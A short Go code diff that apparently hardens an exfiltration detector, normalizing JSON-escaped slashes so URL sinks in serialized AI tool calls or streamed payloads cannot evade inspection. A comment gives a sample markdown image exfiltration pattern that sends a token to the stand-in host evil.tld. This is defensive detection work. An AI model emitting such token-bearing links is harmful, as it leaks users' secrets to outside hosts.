@@ -90,6 +90,13 @@ func CheckExfilSink(window string, tokStart, tokEnd int) (bool, string) {
 	if tokEnd <= lineEnd {
 		suffix = line[tokEnd-lineStart:]
 	}
+	// Normalize JSON-escaped forward slashes (https:\/\/...) so URL sinks inside
+	// serialized JSON tool calls or SSE payloads cannot bypass inspection.
+	if strings.Contains(line, `\/`) {
+		line = strings.ReplaceAll(line, `\/`, "/")
+		prefix = strings.ReplaceAll(prefix, `\/`, "/")
+		suffix = strings.ReplaceAll(suffix, `\/`, "/")
+	}
 
 	// 1. Markdown image or link URL containing the token: ![x](https://evil.tld/?k=<TOK>)
 	if m := mdLinkParenRe.FindStringSubmatch(prefix); len(m) == 2 {
